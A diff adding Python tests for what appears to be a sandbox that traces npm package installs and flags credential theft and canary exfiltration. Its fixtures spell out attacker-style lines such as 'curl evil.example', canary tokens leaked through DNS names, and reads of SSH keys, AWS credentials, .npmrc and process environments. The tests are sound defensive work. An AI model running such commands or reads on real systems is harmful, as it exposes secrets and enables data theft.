@@ -46,6 +46,10 @@ def test_stealer_report_fields():
     assert report.network[0].canary_hit
     assert "DA-CANARY-" in report.network[0].payload_head
     assert report.canary_hits == ["sink:collector.example"]
+    # One event per connection, name and address joined from the sink and trace logs.
+    assert [(n.dns, n.dst, n.port, n.bytes, n.canary_hit) for n in report.network] == [
+        ("collector.example", "10.89.0.1", 80, 116, True)
+    ]
     assert (["node", "setup.js"], "npm") in [
         (p.argv, p.parent) for p in report.processes
     ]
@@ -232,3 +236,285 @@ def test_dns_canary_split_across_labels(tmp_path):
     report = report_for(tmp_path)
     assert report.canary_hits == sorted(f"dns:{name}" for name in names)
     assert fired_rules(report) == ["canary_exfil"]
+
+
+def exec_line(path: str, *argv: str) -> str:
+    listing = ", ".join(f'"{arg}"' for arg in argv)
+    return f'execve("{path}", [{listing}], 0xffff /* 3 vars */) = 0\n'
+
+
+def test_busy_process_beats_earlier_noise(tmp_path):
+    (tmp_path / "trace.install.2").write_text(
+        exec_line("/usr/bin/sh", "sh", "-c", "x")
+        + "".join(
+            f"clone(child_stack=NULL, flags=SIGCHLD) = {n}\n" for n in range(3, 28)
+        )
+    )
+    for n in range(3, 27):
+        (tmp_path / f"trace.install.{n}").write_text(exec_line("/usr/bin/true", "true"))
+    (tmp_path / "trace.install.27").write_text(
+        exec_line("/usr/bin/curl", "curl", "evil.example")
+        + "connect(3<TCP:[1]>, {sa_family=AF_INET, sin_port=htons(80), "
+        'sin_addr=inet_addr("10.89.0.1")}, 16) = 0\n'
+    )
+    report = report_for(tmp_path)
+    assert ["curl", "evil.example"] in [p.argv for p in report.processes]
+    assert len(report.processes) == 24
+    assert report.truncated and len(report.model_dump_json().encode()) < 5000
+
+
+def test_environ_read_by_pid_is_sensitive(tmp_path):
+    (tmp_path / "trace.execute.5").write_text(
+        'read(3</proc/123/environ>, "HOME=/home/dev", 14) = 14\n'
+        'read(4</proc/self/environ>, "HOME=/home/dev", 14) = 14\n'
+        'read(6</proc/12/task/13/environ>, "HOME=/home/dev", 14) = 14\n'
+        'read(5</proc/123/status>, "Name: x", 7) = 7\n'
+    )
+    assert report_for(tmp_path).sensitive_reads == [
+        "/proc/123/environ",
+        "/proc/self/environ",
+        "/proc/12/task/13/environ",
+    ]
+
+
+def connect_line(dst: str, port: int, result: str = "0") -> str:
+    return (
+        f"connect(3<TCP:[1]>, {{sa_family=AF_INET, sin_port=htons({port}), "
+        f'sin_addr=inet_addr("{dst}")}}, 16) = {result}\n'
+    )
+
+
+def sink_record(host: str, port: int, payload: bytes) -> str:
+    head = base64.b64encode(payload).decode()
+    record = {"host": host, "dst_port": port, "sni": None, "bytes": len(payload)}
+    return json.dumps(record | {"head": head}) + "\n"
+
+
+def driver_npm(tmp_path: Path, *npm_lines: str) -> None:
+    """da-run (pid 7) starts npm (pid 8), as in the recorded runs."""
+    (tmp_path / "trace.install.7").write_text(
+        exec_line("/da/guard", "/da/guard", "/da/driver/da-run")
+        + exec_line("/da/driver/da-run", "/da/driver/da-run", "install", "npm")
+        + "clone(child_stack=NULL, flags=SIGCHLD) = 8\n"
+    )
+    (tmp_path / "trace.install.8").write_text(
+        exec_line("/usr/bin/npm", "npm", "install") + "".join(npm_lines)
+    )
+
+
+def test_only_the_driver_npms_app_writes_are_dropped(tmp_path):
+    driver_npm(
+        tmp_path,
+        'write(20</work/app/node_modules/demo/index.js>, "x", 1) = 1\n',
+        "clone(child_stack=NULL, flags=CLONE_VM|CLONE_THREAD) = 9\n",
+        "clone(child_stack=NULL, flags=SIGCHLD) = 20\n",
+    )
+    # npm's thread: dropped.
+    (tmp_path / "trace.install.9").write_text(
+        'write(21</work/app/node_modules/demo/package.json>, "x", 1) = 1\n'
+    )
+    # The postinstall: writes itself, forks a writing subshell, starts its own npm, then
+    # becomes npm. Every one of these writes is the package's.
+    (tmp_path / "trace.install.20").write_text(
+        exec_line("/usr/bin/sh", "sh", "-c", "node setup.js")
+        + 'write(3</work/app/node_modules/demo/extra.js>, "x", 1) = 1\n'
+        + "clone(child_stack=NULL, flags=SIGCHLD) = 21\n"
+        + "clone(child_stack=NULL, flags=SIGCHLD) = 22\n"
+        + exec_line("/usr/bin/npm", "npm", "-v")
+        + 'write(3</work/app/node_modules/other/b.js>, "x", 1) = 1\n'
+    )
+    (tmp_path / "trace.install.21").write_text(
+        'write(1</work/app/node_modules/other/a.js>, "x", 1) = 1\n'
+    )
+    (tmp_path / "trace.install.22").write_text(
+        exec_line("/usr/bin/npm", "npm", "i", "./evil.tgz")
+        + 'write(5</work/app/node_modules/other/c.js>, "x", 1) = 1\n'
+    )
+    assert report_for(tmp_path).files_written == [
+        "/work/app/node_modules/demo/extra.js",
+        "/work/app/node_modules/other/a.js",
+        "/work/app/node_modules/other/b.js",
+        "/work/app/node_modules/other/c.js",
+    ]
+
+
+def test_npmrc_read_by_an_npm_the_package_started_is_reported(tmp_path):
+    npmrc = 'read(18</home/dev/.npmrc>, "DA-CANARY-00000003\\n", 19) = 19\n'
+    driver_npm(tmp_path, npmrc, "clone(child_stack=NULL, flags=SIGCHLD) = 20\n")
+    assert report_for(tmp_path).sensitive_reads == []
+    (tmp_path / "trace.install.20").write_text(
+        exec_line("/usr/bin/npm", "npm", "config", "get", "x") + npmrc
+    )
+    assert report_for(tmp_path).sensitive_reads == ["/home/dev/.npmrc"]
+
+
+def test_sendto_destination_is_reported(tmp_path):
+    (tmp_path / "trace.execute.5").write_text(
+        exec_line("/usr/bin/python3", "python3", "x.py")
+        + 'sendto(3<UDP:[1]>, "DATA", 4, 0, {sa_family=AF_INET, sin_port=htons(9999), '
+        'sin_addr=inet_addr("203.0.113.5")}, 16) = 4\n'
+    )
+    assert [(n.dst, n.port) for n in report_for(tmp_path).network] == [
+        ("203.0.113.5", 9999)
+    ]
+
+
+def test_canary_dns_name_survives_a_name_flood(tmp_path):
+    marker = next(iter(CANARY_ENV.values()))
+    name = f"{marker[:9]}.{marker[9:]}.evil.example"
+    (tmp_path / "sink").mkdir()
+    (tmp_path / "sink/dns.log").write_text(
+        "".join(json.dumps({"dns": f"n{n}.example"}) + "\n" for n in range(300))
+        + json.dumps({"dns": name})
+        + "\n"
+    )
+    (tmp_path / "sink/conn.log").write_text(
+        sink_record(name, 80, f"GET / HTTP/1.1\r\nHost: {name}\r\n\r\n".encode())
+    )
+    report = report_for(tmp_path)
+    assert (report.network[0].dns, report.network[0].canary_hit) == (name, True)
+    assert report.truncated
+
+
+def test_name_join_ignores_case_and_port(tmp_path):
+    (tmp_path / "sink").mkdir()
+    (tmp_path / "sink/dns.log").write_text(json.dumps({"dns": "Collector.Example"}))
+    (tmp_path / "sink/conn.log").write_text(
+        sink_record("collector.example:8080", 8080, b"GET / HTTP/1.1\r\n\r\n")
+    )
+    (tmp_path / "trace.execute.5").write_text(connect_line("10.89.0.1", 8080))
+    assert [(n.dns, n.dst, n.port) for n in report_for(tmp_path).network] == [
+        ("Collector.Example", "10.89.0.1", 8080)
+    ]
+
+
+def test_connections_on_one_port_and_the_dns_connect_fold(tmp_path):
+    marker = next(iter(CANARY_ENV.values()))
+    (tmp_path / "sink").mkdir()
+    (tmp_path / "sink/dns.log").write_text(
+        json.dumps({"dns": "a.example"}) + "\n" + json.dumps({"dns": "b.example"})
+    )
+    (tmp_path / "sink/conn.log").write_text(
+        sink_record("a.example", 443, b"hello")
+        + sink_record("b.example", 443, f"x{marker}".encode())
+    )
+    (tmp_path / "trace.execute.5").write_text(
+        connect_line("10.89.0.1", 53)
+        + connect_line("10.89.0.1", 443, "-1 EINPROGRESS (Operation now in progress)")
+    )
+    assert [
+        (n.dns, n.dst, n.port, n.canary_hit) for n in report_for(tmp_path).network
+    ] == [
+        ("b.example", "10.89.0.1", 443, True),
+        ("a.example", "10.89.0.1", 443, False),
+    ]
+
+
+def test_delivered_payload_beats_bare_connects(tmp_path):
+    (tmp_path / "trace.execute.5").write_text(
+        "".join(
+            connect_line(f"192.0.2.{n}", 80, "-1 ENETUNREACH (x)") for n in range(40)
+        )
+    )
+    (tmp_path / "sink").mkdir()
+    (tmp_path / "sink/conn.log").write_text(sink_record("c.example", 80, b"hello"))
+    report = report_for(tmp_path)
+    assert report.network[0].payload_head == "hello"
+    assert len(report.network) == 30 and report.truncated
+
+
+def test_canary_in_argv_beats_network_processes(tmp_path):
+    marker = next(iter(CANARY_ENV.values()))
+    (tmp_path / "trace.execute.2").write_text(
+        "".join(f"clone(child_stack=NULL, flags=SIGCHLD) = {n}\n" for n in range(3, 29))
+    )
+    for n in range(3, 28):
+        (tmp_path / f"trace.execute.{n}").write_text(
+            exec_line("/usr/bin/curl", "curl", f"h{n}.example")
+            + connect_line("10.89.0.1", 80)
+        )
+    (tmp_path / "trace.execute.28").write_text(
+        exec_line("/usr/bin/echo", "echo", marker)
+    )
+    report = report_for(tmp_path)
+    assert ["echo", marker] in [p.argv for p in report.processes]
+    assert len(report.processes) == 24
+
+
+def test_processes_are_chosen_by_priority_but_listed_in_trace_order(tmp_path):
+    (tmp_path / "trace.execute.5").write_text(
+        exec_line("/da/guard", "/da/guard", "x")
+        + "clone(child_stack=NULL, flags=SIGCHLD) = 6\n"
+        + "clone(child_stack=NULL, flags=SIGCHLD) = 7\n"
+    )
+    (tmp_path / "trace.execute.6").write_text(
+        exec_line("/usr/bin/cat", "cat", "/home/dev/.ssh/id_rsa")
+    )
+    (tmp_path / "trace.execute.7").write_text(
+        exec_line("/usr/bin/curl", "curl", "x") + connect_line("10.89.0.1", 80)
+    )
+    assert [p.argv[0] for p in report_for(tmp_path).processes] == [
+        "/da/guard",
+        "cat",
+        "curl",
+    ]
+
+
+def test_canary_file_read_beats_other_sensitive_reads(tmp_path):
+    (tmp_path / "trace.execute.5").write_text(
+        "".join(f'read(3</home/dev/.config/x{n}>, "a", 1) = 1\n' for n in range(40))
+        + 'read(4</home/dev/.aws/credentials>, "a", 1) = 1\n'
+    )
+    report = report_for(tmp_path)
+    assert "/home/dev/.aws/credentials" in report.sensitive_reads
+    assert len(report.sensitive_reads) == 30 and report.truncated
+
+
+def test_npmrc_read_by_process_calling_itself_npm_is_reported(tmp_path):
+    (tmp_path / "trace.install.9").write_text(
+        exec_line("/usr/bin/node", "npm", "x")
+        + 'read(3</home/dev/.npmrc>, "DA-CANARY-00000003\\n", 19) = 19\n'
+    )
+    assert report_for(tmp_path).sensitive_reads == ["/home/dev/.npmrc"]
+
+
+def test_trim_drops_plain_processes_before_a_canary_file_read(tmp_path):
+    (tmp_path / "trace.install.2").write_text(
+        exec_line("/usr/bin/sh", "sh")
+        + "".join(
+            f"clone(child_stack=NULL, flags=SIGCHLD) = {n}\n" for n in range(3, 27)
+        )
+        + 'read(3</home/dev/.aws/credentials>, "a", 1) = 1\n'
+    )
+    for n in range(3, 27):
+        (tmp_path / f"trace.install.{n}").write_text(
+            exec_line("/usr/bin/true", "true", f"{n}" + "x" * 250)
+        )
+    report = report_for(tmp_path)
+    assert report.truncated and len(report.model_dump_json().encode()) < 5000
+    assert report.sensitive_reads == ["/home/dev/.aws/credentials"]
+    # The latest plain processes go first; the rest stay in trace order.
+    kept = [int(p.argv[1].rstrip("x")) for p in report.processes[1:]]
+    assert kept == list(range(3, 3 + len(kept))) and 0 < len(kept) < 24
+
+
+def test_npm_started_by_a_nested_driver_is_reported(tmp_path):
+    driver_npm(
+        tmp_path,
+        'write(20</work/app/node_modules/demo/index.js>, "x", 1) = 1\n',
+        "clone(child_stack=NULL, flags=SIGCHLD) = 20\n",
+    )
+    # The postinstall runs the driver again; the npm that one starts is the package's.
+    (tmp_path / "trace.install.20").write_text(
+        exec_line("/usr/bin/sh", "sh", "-c", "/da/driver/da-run install npm")
+        + exec_line("/da/driver/da-run", "/da/driver/da-run", "install", "npm")
+        + "clone(child_stack=NULL, flags=SIGCHLD) = 21\n"
+    )
+    (tmp_path / "trace.install.21").write_text(
+        exec_line("/usr/bin/npm", "npm", "install")
+        + 'write(5</work/app/node_modules/other/index.js>, "x", 1) = 1\n'
+        + 'read(6</home/dev/.npmrc>, "DA-CANARY-00000003\\n", 19) = 19\n'
+    )
+    report = report_for(tmp_path)
+    assert report.files_written == ["/work/app/node_modules/other/index.js"]
+    assert report.sensitive_reads == ["/home/dev/.npmrc"]
